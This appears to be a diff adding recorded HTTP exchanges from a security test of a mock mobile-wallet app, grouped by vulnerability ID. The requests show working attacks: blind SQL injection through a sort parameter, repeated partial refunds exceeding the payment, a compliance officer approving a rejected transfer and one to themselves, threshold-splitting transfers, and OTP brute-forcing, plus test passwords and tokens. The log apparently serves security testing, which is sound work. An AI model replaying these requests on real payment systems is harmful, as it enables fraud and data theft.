+              "created_at": "2026-11-26T20:23:13.229Z",
+              "transfer_id": 8,
+              "memo": "Office catering - 40 cups + samosas",
+              "status": "SETTLED",
+              "counterparty": "Bilal Ahmed"
+            },
+            {
+              "id": 6,
+              "direction": "DEBIT",
+              "amount": "5000.00",
+              "balance_after": "595000.00",
+              "description": "Transfer to Usman Tariq",
+              "created_at": "2026-11-20T16:23:13.172Z",
+              "transfer_id": 1,
+              "memo": "Rent share - flat 4B",
+              "status": "SETTLED",
+              "counterparty": "Usman Tariq"
+            },
+            {
+              "id": 11,
+              "direction": "CREDIT",
+              "amount": "2000.00",
+              "balance_after": "597000.00",
+              "description": "Transfer from Fatima Raza",
+              "created_at": "2026-11-22T22:23:13.191Z",
+              "transfer_id": 3,
+              "memo": "Eid gift",
+              "status": "SETTLED",
+              "counterparty": "Fatima Raza"
+            },
+            {
+              "id": 12,
+              "direction": "DEBIT",
+              "amount": "1200.00",
+              "balance_after": "595800.00",
+              "description": "Transfer to Bilal Ahmed",
+              "created_at": "2026-11-23T21:23:13.199Z",
+              "transfer_id": 4,
+              "memo": "Catering advance",
+              "status": "SETTLED",
+              "counterparty": "Bilal Ahmed"
+            }
+          ]
+        },
+        "ms": 6
+      },
+      {
+        "id": "V10",
+        "method": "GET",
+        "path": "/transactions?sort=(CASE%20WHEN%20(length((SELECT%20email%20FROM%20users%20WHERE%20role%3D'admin'%20LIMIT%201))%3E18)%20THEN%20le.amount%20ELSE%20-le.amount%20END)&dir=DESC",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMDAxMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk4LCJleHAiOjE3OTU4ODc0OTgsInN1YiI6IjQifQ.TNsWdjFtV4G3YC6c8EyEEJYLjJgnx1OlxoV1Rzk10hg"
+        },
+        "reqBody": null,
+        "status": 200,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "page": 1,
+          "transactions": [
+            {
+              "id": 12,
+              "direction": "DEBIT",
+              "amount": "1200.00",
+              "balance_after": "595800.00",
+              "description": "Transfer to Bilal Ahmed",
+              "created_at": "2026-11-23T21:23:13.199Z",
+              "transfer_id": 4,
+              "memo": "Catering advance",
+              "status": "SETTLED",
+              "counterparty": "Bilal Ahmed"
+            },
+            {
+              "id": 11,
+              "direction": "CREDIT",
+              "amount": "2000.00",
+              "balance_after": "597000.00",
+              "description": "Transfer from Fatima Raza",
+              "created_at": "2026-11-22T22:23:13.191Z",
+              "transfer_id": 3,
+              "memo": "Eid gift",
+              "status": "SETTLED",
+              "counterparty": "Fatima Raza"
+            },
+            {
+              "id": 6,
+              "direction": "DEBIT",
+              "amount": "5000.00",
+              "balance_after": "595000.00",
+              "description": "Transfer to Usman Tariq",
+              "created_at": "2026-11-20T16:23:13.172Z",
+              "transfer_id": 1,
+              "memo": "Rent share - flat 4B",
+              "status": "SETTLED",
+              "counterparty": "Usman Tariq"
+            },
+            {
+              "id": 16,
+              "direction": "DEBIT",
+              "amount": "10000.00",
+              "balance_after": "585800.00",
+              "description": "Payment to Bilal Chai Corner",
+              "created_at": "2026-11-26T20:23:13.229Z",
+              "transfer_id": 8,
+              "memo": "Office catering - 40 cups + samosas",
+              "status": "SETTLED",
+              "counterparty": "Bilal Ahmed"
+            },
+            {
+              "id": 3,
+              "direction": "CREDIT",
+              "amount": "600000.00",
+              "balance_after": "600000.00",
+              "description": "Opening balance (bank top-up)",
+              "created_at": "2026-11-18T17:23:13.151Z",
+              "transfer_id": null,
+              "memo": null,
+              "status": null,
+              "counterparty": null
+            }
+          ]
+        },
+        "ms": 6
+      }
+    ]
+  },
+  "V17": {
+    "omitted": 0,
+    "exchanges": [
+      {
+        "id": "V17",
+        "method": "GET",
+        "path": "/merchant/payments",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoibWVyY2hhbnQiLCJwaG9uZSI6IjAzMDAwMDAwMDAzIiwiaWF0IjoxNzk1ODg2NTk3LCJleHAiOjE3OTU4ODc0OTcsInN1YiI6IjMifQ.oeA4SAlxJGRli9VCZdgGiTRBNP-GYtF6Mf8i0Bm4lLI"
+        },
+        "reqBody": null,
+        "status": 200,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "payments": [
+            {
+              "id": 1,
+              "linkId": 1,
+              "merchantId": 1,
+              "payerId": 4,
+              "transferId": 8,
+              "amount": "10000",
+              "refundedAmount": "0",
+              "createdAt": "2026-11-26T20:23:13.229Z",
+              "link": {
+                "code": "chai-catering",
+                "description": "Office catering - 40 cups + samosas"
+              },
+              "refunds": [],
+              "transfer": {
+                "senderWallet": {
+                  "user": {
+                    "fullName": "Ayesha Khan"
+                  }
+                }
+              }
+            }
+          ]
+        },
+        "ms": 15
+      },
+      {
+        "id": "V17",
+        "method": "GET",
+        "path": "/wallets/me",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMDAxMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk4LCJleHAiOjE3OTU4ODc0OTgsInN1YiI6IjQifQ.TNsWdjFtV4G3YC6c8EyEEJYLjJgnx1OlxoV1Rzk10hg"
+        },
+        "reqBody": null,
+        "status": 200,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "wallet": {
+            "id": 4,
+            "currency": "PKR",
+            "balance": "585800"
+          }
+        },
+        "ms": 4
+      },
+      {
+        "id": "V17",
+        "method": "POST",
+        "path": "/merchant/payments/1/refunds",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoibWVyY2hhbnQiLCJwaG9uZSI6IjAzMDAwMDAwMDAzIiwiaWF0IjoxNzk1ODg2NTk3LCJleHAiOjE3OTU4ODc0OTcsInN1YiI6IjMifQ.oeA4SAlxJGRli9VCZdgGiTRBNP-GYtF6Mf8i0Bm4lLI",
+          "Content-Type": "application/json"
+        },
+        "reqBody": {
+          "amount": 9000,
+          "reason": "partial"
+        },
+        "status": 201,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "refund": {
+            "id": 1,
+            "paymentId": 1,
+            "transferId": 10,
+            "amount": "9000",
+            "reason": "partial",
+            "createdAt": "2026-11-28T17:23:21.742Z"
+          },
+          "payment": {
+            "id": 1,
+            "linkId": 1,
+            "merchantId": 1,
+            "payerId": 4,
+            "transferId": 8,
+            "amount": "10000",
+            "refundedAmount": "9000",
+            "createdAt": "2026-11-26T20:23:13.229Z"
+          }
+        },
+        "ms": 31
+      },
+      {
+        "id": "V17",
+        "method": "POST",
+        "path": "/merchant/payments/1/refunds",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoibWVyY2hhbnQiLCJwaG9uZSI6IjAzMDAwMDAwMDAzIiwiaWF0IjoxNzk1ODg2NTk3LCJleHAiOjE3OTU4ODc0OTcsInN1YiI6IjMifQ.oeA4SAlxJGRli9VCZdgGiTRBNP-GYtF6Mf8i0Bm4lLI",
+          "Content-Type": "application/json"
+        },
+        "reqBody": {
+          "amount": 9000,
+          "reason": "partial"
+        },
+        "status": 201,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "refund": {
+            "id": 2,
+            "paymentId": 1,
+            "transferId": 11,
+            "amount": "9000",
+            "reason": "partial",
+            "createdAt": "2026-11-28T17:23:21.766Z"
+          },
+          "payment": {
+            "id": 1,
+            "linkId": 1,
+            "merchantId": 1,
+            "payerId": 4,
+            "transferId": 8,
+            "amount": "10000",
+            "refundedAmount": "18000",
+            "createdAt": "2026-11-26T20:23:13.229Z"
+          }
+        },
+        "ms": 23
+      },
+      {
+        "id": "V17",
+        "method": "POST",
+        "path": "/merchant/payments/1/refunds",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoibWVyY2hhbnQiLCJwaG9uZSI6IjAzMDAwMDAwMDAzIiwiaWF0IjoxNzk1ODg2NTk3LCJleHAiOjE3OTU4ODc0OTcsInN1YiI6IjMifQ.oeA4SAlxJGRli9VCZdgGiTRBNP-GYtF6Mf8i0Bm4lLI",
+          "Content-Type": "application/json"
+        },
+        "reqBody": {
+          "amount": 9000,
+          "reason": "partial"
+        },
+        "status": 201,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "refund": {
+            "id": 3,
+            "paymentId": 1,
+            "transferId": 12,
+            "amount": "9000",
+            "reason": "partial",
+            "createdAt": "2026-11-28T17:23:21.790Z"
+          },
+          "payment": {
+            "id": 1,
+            "linkId": 1,
+            "merchantId": 1,
+            "payerId": 4,
+            "transferId": 8,
+            "amount": "10000",
+            "refundedAmount": "27000",
+            "createdAt": "2026-11-26T20:23:13.229Z"
+          }
+        },
+        "ms": 24
+      },
+      {
+        "id": "V17",
+        "method": "POST",
+        "path": "/merchant/payments/1/refunds",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoibWVyY2hhbnQiLCJwaG9uZSI6IjAzMDAwMDAwMDAzIiwiaWF0IjoxNzk1ODg2NTk3LCJleHAiOjE3OTU4ODc0OTcsInN1YiI6IjMifQ.oeA4SAlxJGRli9VCZdgGiTRBNP-GYtF6Mf8i0Bm4lLI",
+          "Content-Type": "application/json"
+        },
+        "reqBody": {
+          "amount": 9000,
+          "reason": "partial"
+        },
+        "status": 201,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "refund": {
+            "id": 4,
+            "paymentId": 1,
+            "transferId": 13,
+            "amount": "9000",
+            "reason": "partial",
+            "createdAt": "2026-11-28T17:23:21.813Z"
+          },
+          "payment": {
+            "id": 1,
+            "linkId": 1,
+            "merchantId": 1,
+            "payerId": 4,
+            "transferId": 8,
+            "amount": "10000",
+            "refundedAmount": "36000",
+            "createdAt": "2026-11-26T20:23:13.229Z"
+          }
+        },
+        "ms": 22
+      },
+      {
+        "id": "V17",
+        "method": "POST",
+        "path": "/merchant/payments/1/refunds",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoibWVyY2hhbnQiLCJwaG9uZSI6IjAzMDAwMDAwMDAzIiwiaWF0IjoxNzk1ODg2NTk3LCJleHAiOjE3OTU4ODc0OTcsInN1YiI6IjMifQ.oeA4SAlxJGRli9VCZdgGiTRBNP-GYtF6Mf8i0Bm4lLI",
+          "Content-Type": "application/json"
+        },
+        "reqBody": {
+          "amount": 9000,
+          "reason": "partial"
+        },
+        "status": 201,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "refund": {
+            "id": 5,
+            "paymentId": 1,
+            "transferId": 14,
+            "amount": "9000",
+            "reason": "partial",
+            "createdAt": "2026-11-28T17:23:21.836Z"
+          },
+          "payment": {
+            "id": 1,
+            "linkId": 1,
+            "merchantId": 1,
+            "payerId": 4,
+            "transferId": 8,
+            "amount": "10000",
+            "refundedAmount": "45000",
+            "createdAt": "2026-11-26T20:23:13.229Z"
+          }
+        },
+        "ms": 25
+      },
+      {
+        "id": "V17",
+        "method": "GET",
+        "path": "/wallets/me",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMDAxMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk4LCJleHAiOjE3OTU4ODc0OTgsInN1YiI6IjQifQ.TNsWdjFtV4G3YC6c8EyEEJYLjJgnx1OlxoV1Rzk10hg"
+        },
+        "reqBody": null,
+        "status": 200,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "wallet": {
+            "id": 4,
+            "currency": "PKR",
+            "balance": "630800"
+          }
+        },
+        "ms": 4
+      }
+    ]
+  },
+  "V07": {
+    "omitted": 0,
+    "exchanges": [
+      {
+        "id": "V07",
+        "method": "POST",
+        "path": "/auth/login",
+        "reqHeaders": {
+          "Content-Type": "application/json"
+        },
+        "reqBody": {
+          "identifier": "compliance@finora.local",
+          "password": "Finora@2026"
+        },
+        "status": 200,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8",
+          "set-cookie": [
+            "kp_at=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY29tcGxpYW5jZSIsInBob25lIjoiMDMwMDAwMDAwMDIiLCJpYXQiOjE3OTU4ODY2MDEsImV4cCI6MTc5NTg4NzUwMSwic3ViIjoiMiJ9.HEmZLa9eVc6mYwvNiICUdVBWzqvSAqCmO5JN86kQr3U; Max-Age=900; Path=/; Expires=Sat, 28 Nov 2026 17:38:21 GMT; HttpOnly; Secure; SameSite=None",
+            "kp_rt=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY29tcGxpYW5jZSIsInR5cCI6InJlZnJlc2giLCJpYXQiOjE3OTU4ODY2MDEsImV4cCI6MTc5ODQ3ODYwMSwic3ViIjoiMiJ9.htOBo-EYhhzjVRNbUtQ7TF_yCTenfTVp1v0-YjvDcsw; Max-Age=2592000; Path=/; Expires=Mon, 28 Dec 2026 17:23:21 GMT; HttpOnly; Secure; SameSite=None"
+          ]
+        },
+        "resBody": {
+          "user": {
+            "id": 2,
+            "fullName": "Hamza Qureshi",
+            "phone": "03000000002",
+            "email": "compliance@finora.local",
+            "role": "compliance",
+            "status": "ACTIVE",
+            "kycTier": 2,
+            "dailyLimit": "500000",
+            "createdAt": "2026-11-16T17:23:13.130Z",
+            "wallet": {
+              "id": 2,
+              "currency": "PKR",
+              "balance": "15000"
+            }
+          },
+          "accessToken": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY29tcGxpYW5jZSIsInBob25lIjoiMDMwMDAwMDAwMDIiLCJpYXQiOjE3OTU4ODY2MDEsImV4cCI6MTc5NTg4NzUwMSwic3ViIjoiMiJ9.HEmZLa9eVc6mYwvNiICUdVBWzqvSAqCmO5JN86kQr3U",
+          "refreshToken": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY29tcGxpYW5jZSIsInR5cCI6InJlZnJlc2giLCJpYXQiOjE3OTU4ODY2MDEsImV4cCI6MTc5ODQ3ODYwMSwic3ViIjoiMiJ9.htOBo-EYhhzjVRNbUtQ7TF_yCTenfTVp1v0-YjvDcsw"
+        },
+        "ms": 80
+      },
+      {
+        "id": "V07",
+        "method": "POST",
+        "path": "/compliance/transfers/7/reject",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY29tcGxpYW5jZSIsInBob25lIjoiMDMwMDAwMDAwMDIiLCJpYXQiOjE3OTU4ODY2MDEsImV4cCI6MTc5NTg4NzUwMSwic3ViIjoiMiJ9.HEmZLa9eVc6mYwvNiICUdVBWzqvSAqCmO5JN86kQr3U",
+          "Content-Type": "application/json"
+        },
+        "reqBody": {
+          "reason": "Insufficient documents"
+        },
+        "status": 200,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "transfer": {
+            "id": 7,
+            "kind": "P2P",
+            "senderWalletId": 4,
+            "recipientWalletId": 6,
+            "amount": "150000",
+            "memo": "Wedding hall booking",
+            "status": "REJECTED",
+            "reviewedById": 2,
+            "reviewReason": "Insufficient documents",
+            "disputeReason": null,
+            "createdAt": "2026-11-27T17:23:13.217Z",
+            "settledAt": null
+          }
+        },
+        "ms": 12
+      },
+      {
+        "id": "V07",
+        "method": "POST",
+        "path": "/compliance/transfers/7/approve",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY29tcGxpYW5jZSIsInBob25lIjoiMDMwMDAwMDAwMDIiLCJpYXQiOjE3OTU4ODY2MDEsImV4cCI6MTc5NTg4NzUwMSwic3ViIjoiMiJ9.HEmZLa9eVc6mYwvNiICUdVBWzqvSAqCmO5JN86kQr3U",
+          "Content-Type": "application/json"
+        },
+        "reqBody": {},
+        "status": 200,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "transfer": {
+            "id": 7,
+            "kind": "P2P",
+            "senderWalletId": 4,
+            "recipientWalletId": 6,
+            "amount": "150000",
+            "memo": "Wedding hall booking",
+            "status": "SETTLED",
+            "reviewedById": 2,
+            "reviewReason": null,
+            "disputeReason": null,
+            "createdAt": "2026-11-27T17:23:13.217Z",
+            "settledAt": "2026-11-28T17:23:21.969Z"
+          }
+        },
+        "ms": 31
+      },
+      {
+        "id": "V07",
+        "method": "POST",
+        "path": "/transfers",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMDAxMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk4LCJleHAiOjE3OTU4ODc0OTgsInN1YiI6IjQifQ.TNsWdjFtV4G3YC6c8EyEEJYLjJgnx1OlxoV1Rzk10hg",
+          "Content-Type": "application/json"
+        },
+        "reqBody": {
+          "recipientPhone": "03000000002",
+          "amount": 101000,
+          "memo": "Consultancy fee"
+        },
+        "status": 201,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "transfer": {
+            "id": 15,
+            "kind": "P2P",
+            "senderWalletId": 4,
+            "recipientWalletId": 2,
+            "amount": "101000",
+            "memo": "Consultancy fee",
+            "status": "PENDING_OTP",
+            "reviewedById": null,
+            "reviewReason": null,
+            "disputeReason": null,
+            "createdAt": "2026-11-28T17:23:21.984Z",
+            "settledAt": null
+          },
+          "recipient": {
+            "fullName": "Hamza Qureshi"
+          },
+          "otpSentTo": "ayesha@example.pk"
+        },
+        "ms": 23
+      },
+      {
+        "id": "V07",
+        "method": "POST",
+        "path": "/transfers/15/confirm",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMDAxMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk4LCJleHAiOjE3OTU4ODc0OTgsInN1YiI6IjQifQ.TNsWdjFtV4G3YC6c8EyEEJYLjJgnx1OlxoV1Rzk10hg",
+          "Content-Type": "application/json"
+        },
+        "reqBody": {
+          "otp": "3717"
+        },
+        "status": 200,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "transfer": {
+            "id": 15,
+            "kind": "P2P",
+            "senderWalletId": 4,
+            "recipientWalletId": 2,
+            "amount": "101000",
+            "memo": "Consultancy fee",
+            "status": "PENDING_REVIEW",
+            "reviewedById": null,
+            "reviewReason": null,
+            "disputeReason": null,
+            "createdAt": "2026-11-28T17:23:21.984Z",
+            "settledAt": null
+          }
+        },
+        "ms": 12
+      },
+      {
+        "id": "V07",
+        "method": "POST",
+        "path": "/compliance/transfers/15/approve",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY29tcGxpYW5jZSIsInBob25lIjoiMDMwMDAwMDAwMDIiLCJpYXQiOjE3OTU4ODY2MDEsImV4cCI6MTc5NTg4NzUwMSwic3ViIjoiMiJ9.HEmZLa9eVc6mYwvNiICUdVBWzqvSAqCmO5JN86kQr3U",
+          "Content-Type": "application/json"
+        },
+        "reqBody": {},
+        "status": 200,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "transfer": {
+            "id": 15,
+            "kind": "P2P",
+            "senderWalletId": 4,
+            "recipientWalletId": 2,
+            "amount": "101000",
+            "memo": "Consultancy fee",
+            "status": "SETTLED",
+            "reviewedById": 2,
+            "reviewReason": null,
+            "disputeReason": null,
+            "createdAt": "2026-11-28T17:23:21.984Z",
+            "settledAt": "2026-11-28T17:23:22.036Z"
+          }
+        },
+        "ms": 23
+      }
+    ]
+  },
+  "V18": {
+    "omitted": 0,
+    "exchanges": [
+      {
+        "id": "V18",
+        "method": "POST",
+        "path": "/transfers",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoibWVyY2hhbnQiLCJwaG9uZSI6IjAzMDAwMDAwMDAzIiwiaWF0IjoxNzk1ODg2NTk3LCJleHAiOjE3OTU4ODc0OTcsInN1YiI6IjMifQ.oeA4SAlxJGRli9VCZdgGiTRBNP-GYtF6Mf8i0Bm4lLI",
+          "Content-Type": "application/json"
+        },
+        "reqBody": {
+          "recipientPhone": "03111234567",
+          "amount": 99000,
+          "memo": "Supplier payment 1/2"
+        },
+        "status": 201,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "transfer": {
+            "id": 16,
+            "kind": "P2P",
+            "senderWalletId": 3,
+            "recipientWalletId": 5,
+            "amount": "99000",
+            "memo": "Supplier payment 1/2",
+            "status": "PENDING_OTP",
+            "reviewedById": null,
+            "reviewReason": null,
+            "disputeReason": null,
+            "createdAt": "2026-11-28T17:23:22.049Z",
+            "settledAt": null
+          },
+          "recipient": {
+            "fullName": "Usman Tariq"
+          },
+          "otpSentTo": "merchant@finora.local"
+        },
+        "ms": 16
+      },
+      {
+        "id": "V18",
+        "method": "POST",
+        "path": "/transfers/16/confirm",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoibWVyY2hhbnQiLCJwaG9uZSI6IjAzMDAwMDAwMDAzIiwiaWF0IjoxNzk1ODg2NTk3LCJleHAiOjE3OTU4ODc0OTcsInN1YiI6IjMifQ.oeA4SAlxJGRli9VCZdgGiTRBNP-GYtF6Mf8i0Bm4lLI",
+          "Content-Type": "application/json"
+        },
+        "reqBody": {
+          "otp": "3715"
+        },
+        "status": 200,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "transfer": {
+            "id": 16,
+            "kind": "P2P",
+            "senderWalletId": 3,
+            "recipientWalletId": 5,
+            "amount": "99000",
+            "memo": "Supplier payment 1/2",
+            "status": "SETTLED",
+            "reviewedById": null,
+            "reviewReason": null,
+            "disputeReason": null,
+            "createdAt": "2026-11-28T17:23:22.049Z",
+            "settledAt": "2026-11-28T17:23:22.081Z"
+          }
+        },
+        "ms": 22
+      },
+      {
+        "id": "V18",
+        "method": "POST",
+        "path": "/transfers",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoibWVyY2hhbnQiLCJwaG9uZSI6IjAzMDAwMDAwMDAzIiwiaWF0IjoxNzk1ODg2NTk3LCJleHAiOjE3OTU4ODc0OTcsInN1YiI6IjMifQ.oeA4SAlxJGRli9VCZdgGiTRBNP-GYtF6Mf8i0Bm4lLI",
+          "Content-Type": "application/json"
+        },
+        "reqBody": {
+          "recipientPhone": "03111234567",
+          "amount": 99000,
+          "memo": "Supplier payment 2/2"
+        },
+        "status": 201,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "transfer": {
+            "id": 17,
+            "kind": "P2P",
+            "senderWalletId": 3,
+            "recipientWalletId": 5,
+            "amount": "99000",
+            "memo": "Supplier payment 2/2",
+            "status": "PENDING_OTP",
+            "reviewedById": null,
+            "reviewReason": null,
+            "disputeReason": null,
+            "createdAt": "2026-11-28T17:23:22.093Z",
+            "settledAt": null
+          },
+          "recipient": {
+            "fullName": "Usman Tariq"
+          },
+          "otpSentTo": "merchant@finora.local"
+        },
+        "ms": 17
+      },
+      {
+        "id": "V18",
+        "method": "POST",
+        "path": "/transfers/17/confirm",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoibWVyY2hhbnQiLCJwaG9uZSI6IjAzMDAwMDAwMDAzIiwiaWF0IjoxNzk1ODg2NTk3LCJleHAiOjE3OTU4ODc0OTcsInN1YiI6IjMifQ.oeA4SAlxJGRli9VCZdgGiTRBNP-GYtF6Mf8i0Bm4lLI",
+          "Content-Type": "application/json"
+        },
+        "reqBody": {
+          "otp": "3895"
+        },
+        "status": 200,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "transfer": {
+            "id": 17,
+            "kind": "P2P",
+            "senderWalletId": 3,
+            "recipientWalletId": 5,
+            "amount": "99000",
+            "memo": "Supplier payment 2/2",
+            "status": "SETTLED",
+            "reviewedById": null,
+            "reviewReason": null,
+            "disputeReason": null,
+            "createdAt": "2026-11-28T17:23:22.093Z",
+            "settledAt": "2026-11-28T17:23:22.127Z"
+          }
+        },
+        "ms": 24
+      }
+    ]
+  },
+  "V04": {
+    "omitted": 5190,
+    "exchanges": [
+      {
+        "id": "V04",
+        "method": "POST",
+        "path": "/transfers",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMTExMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk3LCJleHAiOjE3OTU4ODc0OTcsInN1YiI6IjUifQ.2MS-ZCf_-Q1Gp97dV90LcH8UROFdiNQeg-0tJpgCAqE",
+          "Content-Type": "application/json"
+        },
+        "reqBody": {
+          "recipientPhone": "03331234567",
+          "amount": 100,
+          "memo": "otp test"
+        },
+        "status": 201,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "transfer": {
+            "id": 18,
+            "kind": "P2P",
+            "senderWalletId": 5,
+            "recipientWalletId": 7,
+            "amount": "100",
+            "memo": "otp test",
+            "status": "PENDING_OTP",
+            "reviewedById": null,
+            "reviewReason": null,
+            "disputeReason": null,
+            "createdAt": "2026-11-28T17:23:22.143Z",
+            "settledAt": null
+          },
+          "recipient": {
+            "fullName": "Ali Hassan"
+          },
+          "otpSentTo": "usman@example.pk"
+        },
+        "ms": 21
+      },
+      {
+        "id": "V04",
+        "method": "POST",
+        "path": "/transfers/18/confirm",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMTExMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk3LCJleHAiOjE3OTU4ODc0OTcsInN1YiI6IjUifQ.2MS-ZCf_-Q1Gp97dV90LcH8UROFdiNQeg-0tJpgCAqE",
+          "Content-Type": "application/json"
+        },
+        "reqBody": {
+          "otp": "0000"
+        },
+        "status": 400,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "error": "Incorrect OTP"
+        },
+        "ms": 72
+      },
+      {
+        "id": "V04",
+        "method": "POST",
+        "path": "/transfers/18/confirm",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMTExMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk3LCJleHAiOjE3OTU4ODc0OTcsInN1YiI6IjUifQ.2MS-ZCf_-Q1Gp97dV90LcH8UROFdiNQeg-0tJpgCAqE",
+          "Content-Type": "application/json"
+        },
+        "reqBody": {
+          "otp": "0002"
+        },
+        "status": 400,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "error": "Incorrect OTP"
+        },
+        "ms": 72
+      },
+      {
+        "id": "V04",
+        "method": "POST",
+        "path": "/transfers/18/confirm",
+        "reqHeaders": {
